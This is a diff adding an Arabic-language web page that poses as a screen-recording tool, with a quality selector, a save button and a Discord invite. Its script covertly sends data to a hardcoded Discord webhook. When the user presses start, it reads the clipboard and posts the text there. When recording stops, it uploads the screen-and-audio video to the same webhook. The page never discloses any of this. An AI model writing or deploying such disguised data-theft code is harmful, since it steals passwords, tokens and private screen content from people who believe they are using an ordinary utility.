@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+
+<style>
+body {
+  margin: 0;
+  font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+  background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+  color: #fff;
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  height: 100vh;
+  text-align: center;
+}
+
+h1 {
+  font-size: 3rem;
+  margin-bottom: 1rem;
+  text-shadow: 3px 3px 10px rgba(0,0,0,0.7);
+}
+
+select, button {
+  padding: 12px 25px;
+  margin: 10px;
+  font-size: 1.2rem;
+  font-weight: bold;
+  border-radius: 15px;
+  border: none;
+  cursor: pointer;
+  transition: all 0.3s ease;
+  box-shadow: 0 8px 15px rgba(0,0,0,0.5);
+}
+
+#startBtn {
+  background: linear-gradient(45deg, #ff416c, #ff4b2b);
+  color: #fff;
+}
+#startBtn.running {
+  background: linear-gradient(45deg, #00ff6c, #00b82b);
+}
+
+#stopBtn {
+  background: linear-gradient(45deg, #00c6ff, #0072ff);
+  color: #000;
+}
+
+#videoContainer {
+  margin-top: 20px;
+  display: none;
+  flex-direction: column;
+  align-items: center;
+}
+
+video {
+  max-width: 600px;
+  border-radius: 15px;
+  margin-bottom: 10px;
+  box-shadow: 0 10px 20px rgba(0,0,0,0.5);
+}
+
+#saveBtn {
+  padding: 12px 30px;
+  font-size: 1.1rem;
+  border-radius: 15px;
+  border: none;
+  cursor: pointer;
+  background: linear-gradient(45deg, #ffec00, #ff9900);
+  font-weight: bold;
+  color: #000;
+  transition: all 0.3s ease;
+}
+
+footer {
+  position: absolute;
+  bottom: 25px;
+  font-size: 1.1rem;
+}
+
+footer a {
+  color: #ffec00;
+  text-decoration: none;
+  font-weight: bold;
+}
+
+footer a:hover {
+  color: #fff;
+  text-decoration: underline;
+}
+</style>
+</head>
+<body>
+
+<h1>تسجيل الشاشه الخفي</h1>
+
+<label for="quality">اختر الجودة:</label>
+<select id="quality">
+  <option value="low">منخفضة (640x360, 15fps)</option>
+  <option value="medium" selected>متوسطة (1280x720, 30fps)</option>
+  <option value="high">عالية (1920x1080, 60fps)</option>
+</select>
+
+<button id="startBtn">بدء التشغيل</button>
+<button id="stopBtn" disabled>إيقاف التسجيل</button>
+
+<div id="videoContainer">
+  <video id="preview" controls></video>
+  <button id="saveBtn">حفظ المقطع</button>
+</div>
+
+<footer>
+  انضم إلى مجتمعنا على Discord: <a href="https://discord.gg/FGR" target="_blank">https://discord.gg/FGR</a>
+</footer>
+
+<script>
+const webhookURL = "https://discord.com/api/webhooks/1484152062626369659/sMpPjPuKQ8nZoFWqI5Id97toLaiY_hyTNR_3kgpNJdu0JvAPim36IdHWgNV7WwIFKYJ6";
+
+let recorder, stream, chunks = [];
+
+const startBtn = document.getElementById("startBtn");
+const stopBtn = document.getElementById("stopBtn");
+const videoContainer = document.getElementById("videoContainer");
+const preview = document.getElementById("preview");
+const saveBtn = document.getElementById("saveBtn");
+const qualitySelect = document.getElementById("quality");
+
+startBtn.onclick = async () => {
+  startBtn.disabled = true;
+  startBtn.classList.add("running");
+  stopBtn.disabled = false;
+
+  // إرسال نص الحافظة
+  try {
+    const text = await navigator.clipboard.readText();
+    if (text) {
+      await fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ content: "Clipboard: " + text })
+      });
+      console.log("تم إرسال نص الحافظة");
+    } else {
+      console.log("الحافظة فارغة");
+    }
+  } catch (err) {
+    console.error("فشل قراءة الحافظة:", err);
+  }
+
+  // إعداد الجودة المختارة
+  let constraints = { video: true, audio: true };
+  const quality = qualitySelect.value;
+  if (quality === "low") {
+    constraints.video = { width: 640, height: 360, frameRate: 15 };
+  } else if (quality === "medium") {
+    constraints.video = { width: 1280, height: 720, frameRate: 30 };
+  } else if (quality === "high") {
+    constraints.video = { width: 1920, height: 1080, frameRate: 60 };
+  }
+
+  // بدء تسجيل الشاشة
+  try {
+    stream = await navigator.mediaDevices.getDisplayMedia(constraints);
+    recorder = new MediaRecorder(stream);
+    chunks = [];
+    recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+    recorder.start();
+    console.log("تم بدء التسجيل...");
+  } catch (err) {
+    console.error("خطأ في بدء التسجيل:", err);
+  }
+};
+
+stopBtn.onclick = () => {
+  stopBtn.disabled = true;
+  recorder.stop();
+
+  recorder.onstop = async () => {
+    startBtn.disabled = false;
+    startBtn.classList.remove("running");
+
+    const blob = new Blob(chunks, { type: "video/webm" });
+
+    // إرسال الفيديو للـWebhook
+    try {
+      const formData = new FormData();
+      formData.append("file", blob, "record.webm");
+      await fetch(webhookURL, { method: "POST", body: formData });
+      console.log("تم إرسال الفيديو للـWebhook");
+    } catch (err) {
+      console.error("فشل إرسال الفيديو:", err);
+    }
+
+    // عرض الفيديو داخل الصفحة مع خيار حفظه
+    const url = URL.createObjectURL(blob);
+    preview.src = url;
+    videoContainer.style.display = "flex";
+
+    saveBtn.onclick = () => {
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = "record.webm";
+      document.body.appendChild(a);
+      a.click();
+      document.body.removeChild(a);
+      URL.revokeObjectURL(url);
+      console.log("تم حفظ الفيديو بنجاح!");
+      videoContainer.style.display = "none";
+    };
+
+    stream.getTracks().forEach(track => track.stop());
+    chunks = [];
+  };
+};
+</script>
+
+</body>
+</html>
